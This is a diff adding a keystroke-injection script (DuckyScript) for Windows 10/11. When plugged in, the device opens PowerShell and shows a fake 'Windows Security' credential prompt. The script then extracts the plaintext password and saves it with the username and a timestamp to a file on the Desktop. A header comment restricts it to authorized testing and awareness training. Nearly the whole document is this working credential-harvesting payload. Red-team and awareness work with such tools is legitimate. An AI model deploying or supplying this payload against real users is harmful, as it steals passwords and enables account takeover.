@@ -1,0 +1,20 @@
+REM Fake Windows Login Prompt
+REM Creates realistic credential prompt to capture password
+REM Target: Windows 10/11
+REM NOTE: For authorized security testing and social engineering awareness training ONLY
+REM Captured credentials saved to Desktop
+
+DELAY 2000
+GUI r
+DELAY 500
+STRING powershell
+ENTER
+DELAY 1500
+STRING $c=Get-Credential -Message "Windows Security" -UserName $env:USERNAME
+ENTER
+STRING $p=$c.GetNetworkCredential().Password
+ENTER
+STRING "User: $env:USERNAME | Pass: $p | Time: $(Get-Date)" | Out-File "$env:USERPROFILE\Desktop\credentials.txt"
+ENTER
+STRING exit
+ENTER
